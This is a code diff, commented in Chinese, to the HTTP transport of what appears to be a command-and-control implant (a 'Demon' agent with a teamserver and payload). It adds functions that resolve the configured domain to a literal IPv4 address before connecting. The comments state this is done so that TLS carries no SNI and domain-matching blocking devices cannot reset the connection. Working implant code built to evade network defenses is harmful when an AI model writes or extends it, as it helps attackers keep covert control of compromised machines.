@@ -2,6 +2,9 @@
 
 #include <core/TransportHttp.h>
 #include <core/MiniStd.h>
+/* InitWSA 定义在 core/Socket.c，此处只做前向声明：Socket.h 会重复定义
+ * winsock2 的结构体，而 Demon.h 已经包含过 winsock2.h，不能直接 include。 */
+BOOL InitWSA( VOID );
 
 #ifdef TRANSPORT_HTTP
 
@@ -229,6 +232,125 @@ static LPWSTR HttpComposeUrlForProxyLookup(
     );
 }
 
+/* ---------------------------------------------------------------------------
+ * ARC-10: 域名先解析、再用 IP 建连
+ *
+ * 背景：部分链路上存在按 TLS ClientHello 的 SNI 字段做匹配的阻断设备，
+ * 命中被针对的域名时会在 TCP 建连之后立刻回 RST，TLS 永远握不上手。
+ *
+ * 做法：配置里的 Host 写成域名时，建立连接前先解析成 IPv4 字面量，
+ * 再把字面量交给 WinHttpConnect。Schannel 对 IP 字面量不发送 SNI 扩展，
+ * ClientHello 里就没有可被匹配的域名特征。
+ *
+ * 附带收益：每次重连都会重新解析，服务器换 IP 后无需重新生成载荷。
+ *
+ * 配置里本来就是 IP 时原样使用，不产生额外网络请求；
+ * 解析失败时回退到原始域名（此时会正常发送 SNI，行为与改动前一致）。
+ * ------------------------------------------------------------------------- */
+
+/* 判断 Host 是否为 IPv4 点分十进制字面量。 */
+BOOL HttpHostIsIpv4Literal( LPCWSTR Host )
+{
+    DWORD Octet  = 0;
+    DWORD Octets = 0;
+    DWORD Digits = 0;
+
+    if ( ! Host )
+        return FALSE;
+
+    for ( ; *Host; Host++ ) {
+        if ( *Host >= L'0' && *Host <= L'9' ) {
+            /* 单段最多 3 位且不超过 255，否则不是合法 IPv4 字面量 */
+            Octet = Octet * 10 + ( DWORD )( *Host - L'0' );
+            if ( ++Digits > 3 || Octet > 255 )
+                return FALSE;
+        } else if ( *Host == L'.' ) {
+            if ( Digits == 0 )
+                return FALSE;
+            Octets++;
+            Octet  = 0;
+            Digits = 0;
+        } else {
+            return FALSE;
+        }
+    }
+
+    return Digits > 0 && Octets == 3;
+}
+
+/* 把域名解析成 IPv4 字面量写入 Out（容量至少 16 个 WCHAR）。
+ * 成功返回 TRUE；失败返回 FALSE，调用方应继续使用原始域名。 */
+BOOL HttpResolveHostToIpv4( LPCWSTR Host, WCHAR Out[ 16 ] )
+{
+    CHAR       AnsiHost[ 256 ] = { 0 };
+    ADDRINFOA  Hints           = { 0 };
+    PADDRINFOA Result          = NULL;
+    PBYTE      Address         = NULL;
+    WCHAR      Text[ 16 ]      = { 0 };
+    DWORD      Written         = 0;
+    SIZE_T     Index           = 0;
+    DWORD      Part            = 0;
+
+    if ( ! Host || ! Instance->Win32.getaddrinfo || ! Instance->Win32.freeaddrinfo )
+        return FALSE;
+
+    /* 动态表里只有 Win32 的 ANSI 版 getaddrinfo，因此要求域名是纯 ASCII。
+     * 国际化域名在配置阶段已由 teamserver 转成 punycode。 */
+    for ( Index = 0; Host[ Index ]; Index++ ) {
+        if ( Host[ Index ] > 0x7F || Index >= sizeof( AnsiHost ) - 1 )
+            return FALSE;
+        AnsiHost[ Index ] = ( CHAR ) Host[ Index ];
+    }
+    AnsiHost[ Index ] = 0;
+
+    /* getaddrinfo 依赖 Winsock 初始化；HTTP 传输路径上未必已经初始化过。
+     * InitWSA 内部有幂等保护，重复调用不会重复 WSAStartup。 */
+    if ( ! InitWSA() )
+        return FALSE;
+
+    Hints.ai_family   = AF_INET;
+    Hints.ai_socktype = SOCK_STREAM;
+
+    if ( Instance->Win32.getaddrinfo( AnsiHost, NULL, &Hints, &Result ) != 0 || ! Result )
+        return FALSE;
+
+    if ( Result->ai_addr && Result->ai_addrlen >= sizeof( struct sockaddr_in ) )
+        Address = ( PBYTE ) &( ( struct sockaddr_in * ) Result->ai_addr )->sin_addr;
+
+    /* sin_addr 已是网络字节序，按字节拼点分十进制，
+     * 避免依赖 libc 的格式化函数（payload 不链接 CRT）。 */
+    if ( Address ) {
+        for ( Part = 0; Part < 4; Part++ ) {
+            DWORD Value = Address[ Part ];
+            WCHAR Digits[ 3 ];
+            DWORD Count = 0;
+            DWORD i;
+
+            if ( Value >= 100 )
+                Digits[ Count++ ] = ( WCHAR )( L'0' + Value / 100 );
+            if ( Value >= 10 )
+                Digits[ Count++ ] = ( WCHAR )( L'0' + ( Value / 10 ) % 10 );
+            Digits[ Count++ ] = ( WCHAR )( L'0' + Value % 10 );
+
+            for ( i = 0; i < Count; i++ )
+                Text[ Written++ ] = Digits[ i ];
+
+            if ( Part < 3 )
+                Text[ Written++ ] = L'.';
+        }
+        Text[ Written ] = 0;
+    }
+
+    Instance->Win32.freeaddrinfo( Result );
+
+    if ( ! Address )
+        return FALSE;
+
+    MemCopy( Out, Text, ( Written + 1 ) * sizeof( WCHAR ) );
+
+    return TRUE;
+}
+
 /*!
  * @brief
  *  send a http request
@@ -260,6 +382,8 @@ BOOL HttpSend(
     PVOID   RespBuffer     = { 0 };
     SIZE_T  RespSize       = { 0 };
     BOOL    Successful     = { 0 };
+    LPCWSTR ConnectHost    = { 0 };
+    WCHAR   ResolvedHost[ 16 ] = { 0 };
 
     WINHTTP_PROXY_INFO                   ProxyInfo        = { 0 };
     WINHTTP_CURRENT_USER_IE_PROXY_CONFIG ProxyConfig      = { 0 };
@@ -341,10 +465,22 @@ BOOL HttpSend(
     }
 
     /* PRINTF_DONT_SEND( "WinHttpConnect( %x, %ls, %d, 0 )\n", Instance->hHttpSession, Instance->Config.Transport.Host->Host, Instance->Config.Transport.Host->Port ) */
+    /* ARC-10: 配置是域名时先解析成 IP 再建连 —— Schannel 对 IP 不发 SNI。 */
+    ConnectHost = Instance->Config.Transport.Host->Host;
+    if ( ConnectHost && ! HttpHostIsIpv4Literal( ConnectHost ) ) {
+        if ( HttpResolveHostToIpv4( ConnectHost, ResolvedHost ) ) {
+            PRINTF_DONT_SEND( "Host resolved: %ls -> %ls (no SNI)\n", ConnectHost, ResolvedHost )
+            HTTP_LOG( "host resolved to literal IP (no SNI)" );
+            ConnectHost = ResolvedHost;
+        } else {
+            HTTP_LOG( "host resolution failed, falling back to configured domain" );
+        }
+    }
+
     HTTP_LOG( "WinHttpConnect enter" );
     if ( ! ( Connect = Instance->Win32.WinHttpConnect(
         Instance->hHttpSession,
-        Instance->Config.Transport.Host->Host,
+        ConnectHost,
         Instance->Config.Transport.Host->Port,
         0
     ) ) ) {
